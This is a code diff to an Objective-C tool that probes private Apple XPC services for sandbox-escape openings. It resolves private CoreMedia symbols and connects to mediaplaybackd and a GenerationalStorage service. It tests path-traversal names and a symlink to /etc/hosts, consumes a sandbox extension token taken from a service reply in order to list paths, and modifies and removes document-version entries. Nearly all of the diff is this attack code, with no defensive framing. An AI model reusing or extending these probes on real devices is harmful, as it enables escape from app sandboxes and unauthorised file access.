@@ -322,7 +322,18 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
         }
         [report appendFormat:@"  mediaplaybackd figKeys: [%@]\n", [figProbeOut componentsJoinedByString:@" | "]];
 
-        // Probe FigNSXPCConnection directly against mediaplaybackd without invoking raw C FigXPC stubs
+        // Probe FigNSXPCConnection & FigXPCRemoteClient symbol provenance
+        void *cmFw2 = dlopen("/System/Library/Frameworks/CoreMedia.framework/CoreMedia", RTLD_LAZY);
+        void *figRcSym = cmFw2 ? dlsym(cmFw2, "FigXPCRemoteClientCreate") : NULL;
+        void *figBsSym = cmFw2 ? dlsym(cmFw2, "FigByteStreamCreateRemote") : NULL;
+        Dl_info rcInfo = {0}, bsInfo = {0};
+        if (figRcSym) dladdr(figRcSym, &rcInfo);
+        if (figBsSym) dladdr(figBsSym, &bsInfo);
+        [report appendFormat:@"  CoreMedia FigXPC dladdr: rc=%s(%p) bs=%s(%p)\n",
+         rcInfo.dli_fname ? strrchr(rcInfo.dli_fname, '/') ? strrchr(rcInfo.dli_fname, '/') + 1 : rcInfo.dli_fname : "none",
+         figRcSym,
+         bsInfo.dli_fname ? strrchr(bsInfo.dli_fname, '/') ? strrchr(bsInfo.dli_fname, '/') + 1 : bsInfo.dli_fname : "none",
+         figBsSym];
         Class fnxCls = NSClassFromString(@"FigNSXPCConnection");
         if (fnxCls && [fnxCls instancesRespondToSelector:@selector(initWithMachServiceName:options:)]) {
             id fnx = [(id)[fnxCls alloc] initWithMachServiceName:@"com.apple.coremedia.mediaplaybackd.bytestream.xpc" options:0];
@@ -1435,7 +1446,7 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                 [[NSFileManager defaultManager] createDirectoryAtPath:NSTemporaryDirectory() withIntermediateDirectories:YES attributes:nil error:nil];
                 NSString *cacheDir = NSSearchPathForDirectoriesInDomains(NSCachesDirectory, NSUserDomainMask, YES).firstObject ?: NSTemporaryDirectory();
                 [[NSFileManager defaultManager] createDirectoryAtPath:cacheDir withIntermediateDirectories:YES attributes:nil error:nil];
-                NSString *xpcProbePath = [cacheDir stringByAppendingPathComponent:@"kp5_gs_xpc_probe.txt"];
+                NSString *xpcProbePath = [cacheDir stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_gs_xpc_probe_%d.txt", getpid()]];
                 NSError *xpcWriteErr = nil;
                 BOOL xpcWrote = [@"gs_xpc_probe" writeToFile:xpcProbePath atomically:YES encoding:NSUTF8StringEncoding error:&xpcWriteErr];
                 NSURL *xpcURL = [NSURL fileURLWithPath:xpcProbePath];
@@ -1781,6 +1792,10 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                             SEL closeStSel = NSSelectorFromString(@"permanentStorageClose:");
                             SEL listPathSel = NSSelectorFromString(@"listAdditionsUnderPath:withNameSpace:withOptions:withoutOptions:andEnumerationState:completionHandler:");
                             SEL hintSel = NSSelectorFromString(@"hintDocIDCreationForFileHandle:");
+                            SEL getOneSel = NSSelectorFromString(@"getAdditionInStorage:andNameSpace:named:completionHandler:");
+                            SEL setOptSel = NSSelectorFromString(@"setAdditionOptionsInStorage:nameSpace:additionName:value:reply:");
+                            SEL mergeInfoSel = NSSelectorFromString(@"mergeAdditionInfoValueInStorage:nameSpace:additionName:value:reply:");
+                            SEL remAddsSel = NSSelectorFromString(@"removeAdditionsInStorage:removalInfo:completionHandler:");
                             if (!realIface2) {
                                 @try {
                                     NSMutableSet *gsReplyCls = [replyClasses mutableCopy];
@@ -1790,11 +1805,16 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                                     [openIface setClasses:gsReplyCls forSelector:listStSel argumentIndex:1 ofReply:YES];
                                     [openIface setClasses:gsReplyCls forSelector:getAddsSel argumentIndex:0 ofReply:YES];
                                     [openIface setClasses:gsReplyCls forSelector:getAddsSel argumentIndex:1 ofReply:YES];
+                                    [openIface setClasses:gsReplyCls forSelector:crAddSel argumentIndex:2 ofReply:NO];
                                     [openIface setClasses:gsReplyCls forSelector:crAddSel argumentIndex:0 ofReply:YES];
                                     [openIface setClasses:gsReplyCls forSelector:crAddSel argumentIndex:1 ofReply:YES];
                                     [openIface setClasses:gsReplyCls forSelector:crAddSel argumentIndex:2 ofReply:YES];
                                     [openIface setClasses:gsReplyCls forSelector:listPathSel argumentIndex:0 ofReply:YES];
                                     [openIface setClasses:gsReplyCls forSelector:listPathSel argumentIndex:1 ofReply:YES];
+                                    [openIface setClasses:gsReplyCls forSelector:getOneSel argumentIndex:0 ofReply:YES];
+                                    [openIface setClasses:gsReplyCls forSelector:getOneSel argumentIndex:1 ofReply:YES];
+                                    [openIface setClasses:gsReplyCls forSelector:getOneSel argumentIndex:2 ofReply:YES];
+                                    [openIface setClasses:gsReplyCls forSelector:mergeInfoSel argumentIndex:3 ofReply:NO];
                                 } @catch (NSException *ex) { (void)ex; }
                             }
                             // Run createAdditionInStorage directly on the live open session using staged paths inside stagingPrefix
@@ -1879,10 +1899,12 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                                         [@"inner_body" writeToFile:[realStgDir stringByAppendingPathComponent:@"inner.txt"] atomically:YES encoding:NSUTF8StringEncoding error:nil];
                                         symlink("/etc/hosts", [realStgDir stringByAppendingPathComponent:@"sym_hosts"].fileSystemRepresentation);
 
+                                        NSString *regAddName = [NSString stringWithFormat:@"kp5_stg_reg_%d", getpid()];
+                                        NSString *dirAddName = [NSString stringWithFormat:@"kp5_stg_dir_%d", getpid()];
                                         struct { const char *label; NSString *path; BOOL isDir; NSString *addName; } stgCases[] = {
-                                            { "stgReg", realStgFile, NO, @"kp5_stg_reg_add" },
+                                            { "stgReg", realStgFile, NO, regAddName },
                                             { "stgRegTrav", realStgTravFile, NO, @"../kp5_stg_trav" },
-                                            { "stgDirSym", realStgDir, YES, @"kp5_stg_dir_add" }
+                                            { "stgDirSym", realStgDir, YES, dirAddName }
                                         };
                                         for (size_t sci = 0; sci < sizeof(stgCases) / sizeof(stgCases[0]); sci++) {
                                             int sfd = open(stgCases[sci].path.fileSystemRepresentation, O_RDONLY);
@@ -1907,7 +1929,13 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                                                 if (uVal) createdUrl = [uVal description];
                                                 NSString *d2Prev = @"";
                                                 if (cd2.length > 0 && ((const char *)cd2.bytes)[cd2.length - 1] == '\0') {
-                                                    d2Prev = [NSString stringWithFormat:@"('%s')", (const char *)cd2.bytes];
+                                                    const char *cd2s = (const char *)cd2.bytes;
+                                                    d2Prev = [NSString stringWithFormat:@"('%s')", cd2s];
+                                                    if (!openD2ExtData) {
+                                                        openD2ExtData = [cd2 copy];
+                                                        const char *cSemi = strrchr(cd2s, ';');
+                                                        if (cSemi) openD2Path = [NSString stringWithUTF8String:cSemi + 1];
+                                                    }
                                                 }
                                                 scRes = [NSString stringWithFormat:@"info=%lu u=%@ sID=%@ sz=%@ o=%@ d1=%lu d2=%lu%@ err=%@",
                                                          (unsigned long)info.count,
@@ -1949,9 +1977,6 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                                     [report appendFormat:@"  NSXPC(same-nx sid=%llu) listAdditions: %@\n", testRemoteId, sameListRes];
                                 }
 
-                                SEL getOneSel = NSSelectorFromString(@"getAdditionInStorage:andNameSpace:named:completionHandler:");
-                                SEL setOptSel = NSSelectorFromString(@"setAdditionOptionsInStorage:nameSpace:additionName:value:reply:");
-                                SEL mergeInfoSel = NSSelectorFromString(@"mergeAdditionInfoValueInStorage:nameSpace:additionName:value:reply:");
                                 struct objc_method_description setMd = protocol_getMethodDescription(gsProto, setOptSel, YES, YES);
                                 struct objc_method_description mergeMd = protocol_getMethodDescription(gsProto, mergeInfoSel, YES, YES);
                                 [report appendFormat:@"  NSXPC extraSigs2: getOne=%@ setOpt=(%s|%@) merge=(%s|%@)\n",
@@ -1959,8 +1984,10 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                                  setMd.types ?: "none", repSigDesc(setOptSel),
                                  mergeMd.types ?: "none", repSigDesc(mergeInfoSel)];
 
+                                NSString *qRegName = [NSString stringWithFormat:@"kp5_stg_reg_%d", getpid()];
+                                NSString *qDirName = [NSString stringWithFormat:@"kp5_stg_dir_%d", getpid()];
                                 if (protocol_getMethodDescription(gsProto, getOneSel, YES, YES).name != NULL) {
-                                    for (NSString *targetName in @[@"kp5_stg_reg_add", @"kp5_stg_dir_add"]) {
+                                    for (NSString *targetName in @[qRegName, qDirName]) {
                                         __block NSString *g1Res = @"WAIT";
                                         dispatch_semaphore_t g1Sem = dispatch_semaphore_create(0);
                                         id pG1 = [nxOpen remoteObjectProxyWithErrorHandler:^(NSError *err) {
@@ -1979,7 +2006,7 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                                                 int64_t gh = sc5 ? sc5((const char *)gd2.bytes) : -1;
                                                 struct stat ust = {0};
                                                 int uls = lstat(uPath.fileSystemRepresentation, &ust);
-                                                if ([targetName isEqualToString:@"kp5_stg_dir_add"]) {
+                                                if ([targetName isEqualToString:qDirName]) {
                                                     NSString *symP = [uPath stringByAppendingPathComponent:@"sym_hosts"];
                                                     struct stat sst = {0};
                                                     int sls = lstat(symP.fileSystemRepresentation, &sst);
@@ -2027,10 +2054,10 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                                     };
                                     if (valType[0] == '@') {
                                         ((void (*)(id, SEL, int64_t, NSString *, NSString *, id, void (^)(BOOL, NSError *)))objc_msgSend)(
-                                            pOpt, setOptSel, (int64_t)testRemoteId, @"com.apple.documentversions", @"kp5_stg_reg_add", @1, optBlk);
+                                            pOpt, setOptSel, (int64_t)testRemoteId, @"com.apple.documentversions", qRegName, @1, optBlk);
                                     } else {
                                         ((void (*)(id, SEL, int64_t, NSString *, NSString *, uint64_t, void (^)(BOOL, NSError *)))objc_msgSend)(
-                                            pOpt, setOptSel, (int64_t)testRemoteId, @"com.apple.documentversions", @"kp5_stg_reg_add", 1ULL, optBlk);
+                                            pOpt, setOptSel, (int64_t)testRemoteId, @"com.apple.documentversions", qRegName, 1ULL, optBlk);
                                     }
                                     dispatch_semaphore_wait(oSem3, dispatch_time(DISPATCH_TIME_NOW, 800 * NSEC_PER_MSEC));
                                     [report appendFormat:@"  NSXPC(same-nx sid=%llu) setOptions(t=%s): %@\n", testRemoteId, valType, optRes];
@@ -2046,9 +2073,9 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                                         dispatch_semaphore_signal(mSem);
                                     }];
                                     if (mValType[0] == '@') {
-                                        NSDictionary *mVal = @{ @"kp_meta": @"v27" };
+                                        NSDictionary *mVal = @{ @"kp_meta": @"v29" };
                                         ((void (*)(id, SEL, int64_t, NSString *, NSString *, id, void (^)(BOOL, NSError *)))objc_msgSend)(
-                                            pMrg, mergeInfoSel, (int64_t)testRemoteId, @"com.apple.documentversions", @"kp5_stg_reg_add", mVal, ^(BOOL ok, NSError *e) {
+                                            pMrg, mergeInfoSel, (int64_t)testRemoteId, @"com.apple.documentversions", qRegName, mVal, ^(BOOL ok, NSError *e) {
                                                 mrgRes = [NSString stringWithFormat:@"ok=%d err=%@", (int)ok, e ? e.localizedDescription : @"none"];
                                                 dispatch_semaphore_signal(mSem);
                                             });
@@ -2067,7 +2094,11 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                                     KPSbC6 sc6 = (KPSbC6)dlsym(RTLD_DEFAULT, "sandbox_extension_consume");
                                     KPSbR6 sr6 = (KPSbR6)dlsym(RTLD_DEFAULT, "sandbox_extension_release");
                                     int64_t hExt = sc6 ? sc6((const char *)openD2ExtData.bytes) : -1;
-                                    for (NSString *candP in @[openD2Path, liveStgPfx ?: @"/tmp"]) {
+                                    NSString *cleanD2Path = [openD2Path hasSuffix:@"."] ? [openD2Path substringToIndex:openD2Path.length - 1] : openD2Path;
+                                    NSArray<NSString *> *extCands = cleanD2Path && ![cleanD2Path isEqualToString:openD2Path]
+                                        ? @[openD2Path, cleanD2Path, liveStgPfx ?: @"/tmp"]
+                                        : @[openD2Path, liveStgPfx ?: @"/tmp"];
+                                    for (NSString *candP in extCands) {
                                         __block NSString *lp2Res = @"WAIT";
                                         dispatch_semaphore_t lp2Sem = dispatch_semaphore_create(0);
                                         id pLp2 = [nxOpen remoteObjectProxyWithErrorHandler:^(NSError *err) {
@@ -2084,6 +2115,21 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                                         [report appendFormat:@"  NSXPC(same-nx extHeld) listUnderPath('%@'): %@\n", candP, lp2Res];
                                     }
                                     if (hExt >= 0 && sr6) sr6(hExt);
+                                }
+                                if (xpcStore) {
+                                    SEL rmNsSel = NSSelectorFromString(@"removeAllAdditionsForNamespaces:completionHandler:");
+                                    if ([xpcStore respondsToSelector:rmNsSel]) {
+                                        dispatch_semaphore_t rmSem = dispatch_semaphore_create(0);
+                                        __block NSString *rmRes = @"WAIT";
+                                        ((void (*)(id, SEL, NSArray *, void (^)(NSError *)))objc_msgSend)(
+                                            xpcStore, rmNsSel, @[@"com.apple.documentversions"], ^(NSError *re) {
+                                                rmRes = re ? re.localizedDescription : @"none";
+                                                dispatch_semaphore_signal(rmSem);
+                                            });
+                                        dispatch_semaphore_wait(rmSem, dispatch_time(DISPATCH_TIME_NOW, 800 * NSEC_PER_MSEC));
+                                        [report appendFormat:@"  GS cleanup(removeAll): err=%@\n", rmRes];
+                                    }
+                                    (void)remAddsSel;
                                 }
 
                                 if (liveStgSbH >= 0) {
